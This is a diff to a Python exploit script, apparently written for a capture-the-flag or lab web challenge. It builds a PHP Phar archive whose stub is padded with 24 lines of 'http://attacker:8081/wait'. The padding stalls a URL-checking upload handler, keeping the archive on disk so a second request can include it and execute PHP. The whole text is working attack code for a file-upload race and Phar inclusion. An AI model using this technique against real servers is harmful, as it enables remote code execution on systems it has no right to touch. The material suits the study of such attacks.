@@ -93,23 +93,23 @@ def b64(value):
 def php_phar(path, files):
     source = r'''
 <?php
-$archive = new PharData($argv[1]);
+$archive = new Phar($argv[1]);
+$archive->startBuffering();
 foreach (array_slice($argv, 2) as $item) {
     list($name, $file) = explode("=", $item, 2);
     $archive->addFromString($name, file_get_contents($file));
 }
+$urls = str_repeat("http://attacker:8081/wait\\n", 24);
+$archive->setStub("<?php\\n?>\\n" . $urls . "<?php __HALT_COMPILER(); ?>");
+$archive->stopBuffering();
 '''
-    tar_path = path + ".tar"
     php_file = "/tmp/updown-build-phar.php"
     with open(php_file, "w", encoding="utf-8") as handle:
         handle.write(source)
-    command = ["php", php_file, tar_path]
+    command = ["php", "-d", "phar.readonly=0", php_file, path]
     for name, filename in files.items():
         command.append(name + "=" + filename)
     subprocess.run(command, check=True, stdout=subprocess.PIPE, stderr=subprocess.PIPE)
-    os.replace(tar_path, path)
-    with open(path, "ab") as handle:
-        handle.write(b"\n" + (b"http://attacker:8081/wait\n" * 24))
 
 def wait_upload_path(session, start_epoch, timeout=12):
     candidates = []
@@ -186,15 +186,15 @@ if (is_resource($process)) {
     with open(phar_path, "rb") as handle:
         phar_bytes = handle.read()
     assert len(phar_bytes) < 10000
-    # Confirm PHP can read the tar-based PHAR entry even with trailing monitoring URLs.
+    # Confirm PHP can read the executable PHAR entry while the stub carries monitoring URLs.
     probe = subprocess.run(
         ["php", "-r", 'echo file_get_contents("phar://" . $argv[1] . "/info.php");', phar_path],
         check=True, stdout=subprocess.PIPE, stderr=subprocess.PIPE, text=True
     )
     assert "phpinfo" in probe.stdout.lower()
 
-    # The uploaded tar-based PHAR has trailing URL lines. The checker treats them as
-    # ordinary monitoring inputs, keeping the upload present while a second request includes it.
+    # The executable PHAR stub contains trailing URL-check lines. The upload handler treats them as
+    # ordinary monitoring inputs, keeping the archive present while a second request includes it.
     upload_started = int(time.time())
     upload_result = {}
     def submit_upload():
